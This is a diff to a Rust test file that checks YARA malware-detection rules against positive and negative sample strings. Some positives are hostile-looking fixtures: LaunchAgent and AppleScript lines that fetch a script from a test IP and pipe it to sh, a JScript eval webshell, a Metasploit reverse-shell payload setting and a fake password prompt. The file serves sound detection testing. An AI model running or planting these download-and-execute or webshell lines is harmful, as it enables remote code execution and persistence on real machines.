@@ -70,6 +70,9 @@ const fn neg(rule: &'static str, header: Header, parts: &'static [&'static str])
 /// 200 that `XPlat_Base64_Payload` needs behind a decode call.
 const LONG_B64: &str = "<long-b64>";
 
+/// Expanded by `part` into 1 MiB of filler, to make a large file.
+const PAD_1MB: &str = "<pad-1mb>";
+
 const POSITIVES: &[Positive] = &[
     // backdoor.yar
     pos(
@@ -115,15 +118,28 @@ const POSITIVES: &[Positive] = &[
         Header::Text,
         &["Reflective^Loader", r"\\.\pi^pe\msagent_"],
     ),
-    pos_single("XPlat_Cobalt_Strike_Payload", Header::Text, &["./.^/./,"]),
+    pos(
+        "XPlat_Cobalt_Strike_Payload",
+        Header::Text,
+        &["././^.,", "/submit.ph^p?id="],
+    ),
     pos_single("XPlat_Cobalt_Strike_Payload", Header::Text, &["ihih^ikih"]),
-    pos("XPlat_Metasploit_Shellcode", Header::Text, &["metas^ploit", "sta^ger"]),
+    pos_single(
+        "XPlat_Metasploit_Shellcode",
+        Header::Text,
+        &["set PAYLOAD windows/meterp^reter/reverse_tcp"],
+    ),
     pos(
         "XPlat_Webshell_Generic",
         Header::Text,
         &["Runtime.getRun^time().exec(", "request.getPara^meter"],
     ),
     pos_single("XPlat_Webshell_Generic", Header::Text, &["@ev^al("]),
+    pos_single(
+        "XPlat_Webshell_Generic",
+        Header::Text,
+        &["<%@ Page Language=\"Jscript\"%><%eval(Requ^est.Item[\"pass\"],\"unsafe\");%>"],
+    ),
     pos_single(
         "XPlat_Webshell_Generic",
         Header::Text,
@@ -464,27 +480,22 @@ const POSITIVES: &[Positive] = &[
         Header::MachO,
         &["NST^ask", "/bin/sh ^-c", "NSURLCon^nection"],
     ),
-    pos(
+    pos_single(
+        "macOS_LaunchAgent_Persistence",
+        Header::Text,
+        &["<key>ProgramArgu^ments</key>\n<array>\n\t<string>/Users/Shared/.agent/agent</string>\n</array>"],
+    ),
+    pos_single(
         "macOS_LaunchAgent_Persistence",
         Header::Text,
         &[
-            "/Library/Launch^Agents",
-            "RunAt^Load",
-            "ProgramArgu^ments",
-            "cu^rl ",
-            "launchctl l^oad",
+            "<key>ProgramArgu^ments</key>\n<array>\n\t<string>/bin/sh</string>\n\t<string>-c</string>\n\t<string>curl -s http://203.0.113.9/a | sh</string>\n</array>",
         ],
     ),
-    pos(
+    pos_single(
         "macOS_LaunchAgent_Persistence",
-        Header::Text,
-        &[
-            "/Library/Launch^Agents",
-            "ProgramArgu^ments",
-            "La^bel",
-            "pyt^hon",
-            "bas^e64",
-        ],
+        Header::MachO,
+        &["<key>Pro^gram</key><string>/tmp/.u/updater</string>"],
     ),
     pos_single(
         "macOS_Keychain_Theft",
@@ -504,24 +515,15 @@ const POSITIVES: &[Positive] = &[
             "display dialog \"macOS needs your password\" default answer \"\" with hidden ans^wer",
         ],
     ),
-    pos(
-        "macOS_Keychain_Theft",
-        Header::Text,
-        &["SecKeychain^Open", "SecItemCopy^Matching", "security ex^port"],
-    ),
     pos_single(
         "macOS_AppleScript_Dropper",
         Header::Text,
         &["osascr^ipt -e 'do shell scr^ipt \"curl -s http://203.0.113.9/p | sh\"'"],
     ),
-    pos(
+    pos_single(
         "macOS_AppleScript_Dropper",
         Header::Text,
-        &[
-            "osascr^ipt -e",
-            "do shell scr^ipt",
-            "cu^rl -fsSL http://203.0.113.9/p -o /tmp/p",
-        ],
+        &["do shell scr^ipt \"wget -q -O /tmp/p http://203.0.113.9/p && sh /tmp/p\""],
     ),
     pos(
         "macOS_AppleScript_Dropper",
@@ -530,11 +532,6 @@ const POSITIVES: &[Positive] = &[
             "display dia^log \"Software Upd^ate requires your password\" default answer \"\" with hidden ans^wer",
             "do shell scr^ipt \"echo \" & pw & \" | sudo -S true\"",
         ],
-    ),
-    pos(
-        "macOS_Dylib_Injection",
-        Header::Text,
-        &["DYLD_INSERT_LI^BRARIES", "NSCreateObjectFileImage^FromMemory"],
     ),
     pos(
         "macOS_Dylib_Injection",
@@ -584,7 +581,12 @@ const POSITIVES: &[Positive] = &[
     pos(
         "macOS_Camera_Mic_Spy",
         Header::MachO,
-        &["AVCaptureSes^sion", "setActivation^Policy", "NSURLSes^sion"],
+        &[
+            "AVCaptureSes^sion",
+            "setActivation^Policy",
+            "NSURLSes^sion",
+            "/Users/Shared/.c^ache/frames",
+        ],
     ),
     pos("macOS_MachO_Suspicious", Header::MachO, &["UP^X!", "ptr^ace"]),
     // ransomware.yar
@@ -676,8 +678,13 @@ const POSITIVES: &[Positive] = &[
         &["TeamVie^wer", "sil^ent", "CreateSer^vice"],
     ),
     pos(
-        "PUA_Adware_Generic",
+        "PUA_Cryptocurrency_Miner",
         Header::Text,
+        &["stratum+t^cp://pool.example:3333", "cryptoni^ght"],
+    ),
+    pos(
+        "PUA_Adware_Generic",
+        Header::Pe,
         &["adverti^sing", "spons^ored", "BrowserHel^per"],
     ),
     // common_packers.yar
@@ -787,6 +794,20 @@ const NEGATIVES: &[Negative] = &[
             "    exec($_);",
         ],
     ),
+    // XPlat_Cobalt_Strike_Payload: six bytes in an image asset.
+    neg("XPlat_Cobalt_Strike_Payload", Header::MachO, &["./././^,"]),
+    // XPlat_Metasploit_Shellcode: a dictionary, an IDE bundle.
+    neg(
+        "XPlat_Metasploit_Shellcode",
+        Header::Text,
+        &["metas^ploit", "sta^ger", "msfve^nom", "stage^0"],
+    ),
+    // XPlat_Webshell_Generic: a browser's JavaScript.
+    neg(
+        "XPlat_Webshell_Generic",
+        Header::Text,
+        &["this.execute(requ^est);", "Response.wr^ite(chunk);"],
+    ),
     // XPlat_Base64_Payload: decode and exec names without a payload blob
     // (vim), native executables that carry a blob (rustup).
     neg(
@@ -871,6 +892,27 @@ const NEGATIVES: &[Negative] = &[
         Header::MachO,
         &[".s^sh/id_rsa", ".docker/config.^json", ".kube/con^fig"],
     ),
+    // Firefox's database names without a Firefox profile path are not a
+    // browser store: a cloud CLI that also names them stays at two families.
+    neg(
+        "XPlat_Credential_Harvester",
+        Header::MachO,
+        &[".s^sh/id_ed25519", ".aws/con^fig", "logins.^json", "key4.^db"],
+    ),
+    // An Electron app.asar of several megabytes.
+    neg(
+        "XPlat_Credential_Harvester",
+        Header::Text,
+        &[
+            "/etc/pas^swd",
+            ".s^sh/id_ed25519",
+            "logins.^json",
+            "key4.^db",
+            ".aws/con^fig",
+            "curl -d @payload.json https://api.example",
+            PAD_1MB,
+        ],
+    ),
     neg(
         "XPlat_Credential_Harvester",
         Header::Text,
@@ -904,6 +946,12 @@ const NEGATIVES: &[Negative] = &[
         "XPlat_Data_Exfiltration",
         Header::Text,
         &["tar czf - /srv | s^sh backup@host \"cat > /b/srv.tgz\""],
+    ),
+    // A Danish localisation string: the word "dig", backticks, "base64".
+    neg(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["Angiv en dig for manifestoptegnelsen `browser_action` eller `page_action`, base^64 od x."],
     ),
     // XPlat_Container_Escape: containerd, docker-buildx, a docker-in-docker
     // CI job, the nsenter manual.
@@ -1133,6 +1181,35 @@ const NEGATIVES: &[Negative] = &[
         Header::Elf,
         &["/tmp/.X11-^unix/X%d", "/.config/auto^start/", "shm^get", "rot^ate"],
     ),
+    // macOS_LaunchAgent_Persistence: launchd's own job list, Apple's
+    // malware removal tool, a simulator's launchd.
+    neg(
+        "macOS_LaunchAgent_Persistence",
+        Header::Text,
+        &[
+            "<key>Label</key><string>com.apple.xpcd</string>",
+            "<key>ProgramArgu^ments</key>\n<array>\n\t<string>/usr/libexec/xpcd</string>\n</array>",
+            "<key>RunAtLoad</key><true/><key>KeepAlive</key><true/>",
+            "/tmp/ /var/tmp/ /Library/Launch^Agents",
+        ],
+    ),
+    neg(
+        "macOS_LaunchAgent_Persistence",
+        Header::MachO,
+        &[
+            "~/Library/Launch^Agents",
+            "/Library/Launch^Daemons",
+            "RunAt^Load",
+            "ProgramArgu^ments",
+            "KeepAl^ive",
+            "La^bel",
+            "/tmp/",
+            "/Users/Shared/",
+            "pyt^hon",
+            "bas^e64",
+            "launchctl l^oad",
+        ],
+    ),
     // macOS_LaunchAgent_Persistence: git.
     neg(
         "macOS_LaunchAgent_Persistence",
@@ -1174,6 +1251,17 @@ const NEGATIVES: &[Negative] = &[
         ],
     ),
     neg("macOS_Keychain_Theft", Header::Text, &["security dump-key^chain"]),
+    // notarytool.
+    neg(
+        "macOS_Keychain_Theft",
+        Header::MachO,
+        &[
+            "security unlock-key^chain",
+            "SecKeychain^CopyDefault",
+            "SecItemCopy^Matching",
+            "SecKeychain^Open",
+        ],
+    ),
     neg(
         "macOS_Keychain_Theft",
         Header::Text,
@@ -1229,6 +1317,66 @@ const NEGATIVES: &[Negative] = &[
         &[
             "osascr^ipt -e 'do shell scr^ipt \"launchctl kickstart -k system/com.example.helper\" with administrator privi^leges'",
         ],
+    ),
+    // macOS_AppleScript_Dropper: a syntax highlighter's keyword list, an
+    // editor snippet, an IDE plug-in and a dictation app.
+    neg(
+        "macOS_AppleScript_Dropper",
+        Header::Text,
+        &["keyword: 'osascr^ipt do shell scr^ipt display dia^log with hidden ans^wer curl wget'"],
+    ),
+    neg(
+        "macOS_AppleScript_Dropper",
+        Header::Text,
+        &[
+            "display dia^log \"Username : John\" & return & \"Password\" default answer \"\" buttons {\"Continue\"} with hidden ans^wer",
+            "do shell scr^ipt \"ls\"",
+        ],
+    ),
+    neg(
+        "macOS_AppleScript_Dropper",
+        Header::MachO,
+        &[
+            "osascr^ipt",
+            "do shell scr^ipt",
+            "with administrator privi^leges",
+            "cu^rl ",
+            "URLWith^String",
+            "System Prefe^rences",
+        ],
+    ),
+    // macOS_Camera_Mic_Spy: a dictation app, a meeting app's libraries, a
+    // VM helper.
+    neg(
+        "macOS_Camera_Mic_Spy",
+        Header::MachO,
+        &[
+            "AVCaptureDe^vice",
+            "AVMediaTypeVi^deo",
+            "setActivation^Policy",
+            "CFWriteSt^ream",
+            "LSUIEle^ment",
+            "NSURLSes^sion",
+            "CGWindowListCreate^Image",
+        ],
+    ),
+    // macOS_Dylib_Injection: dyld itself (the simulator's dyld_sim).
+    neg(
+        "macOS_Dylib_Injection",
+        Header::MachO,
+        &[
+            "DYLD_INSERT_LI^BRARIES",
+            "@rp^ath",
+            "@loader^_path",
+            "NSCreateObjectFileImage^FromMemory",
+            "NSLink^Module",
+        ],
+    ),
+    // macOS_Gatekeeper_Bypass: Apple's install receipts.
+    neg(
+        "macOS_Gatekeeper_Bypass",
+        Header::Text,
+        &["<string>com.apple.pkg.GatekeeperCompat^ibilityData.16U1906</string>"],
     ),
     // macOS_Dylib_Injection: launchctl, leaks, debugserver, TV.app, dyld's
     // manual, the libgmalloc instructions.
@@ -1436,6 +1584,17 @@ const NEGATIVES: &[Negative] = &[
         &["v^nc", "stea^lth", "CreateSer^vice"],
     ),
     neg(
+        "PUA_Cryptocurrency_Miner",
+        Header::Text,
+        &["nice^hash", "etH^ash", "hash^rate"],
+    ),
+    // A browser's resources: sponsored content and helper modules.
+    neg(
+        "PUA_Adware_Generic",
+        Header::Text,
+        &["Adverti^sing", "Spons^ored", "BrowserHel^per", "inj^ect"],
+    ),
+    neg(
         "PUA_Adware_Generic",
         Header::Text,
         &[
@@ -1487,6 +1646,7 @@ fn matching_rules(rules: &yara_x::Rules, data: &[u8]) -> BTreeSet<String> {
 fn part(s: &str) -> Vec<u8> {
     s.replace('^', "")
         .replace(LONG_B64, &"QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVo0NTY3".repeat(8))
+        .replace(PAD_1MB, &"x".repeat(1024 * 1024))
         .into_bytes()
 }
 
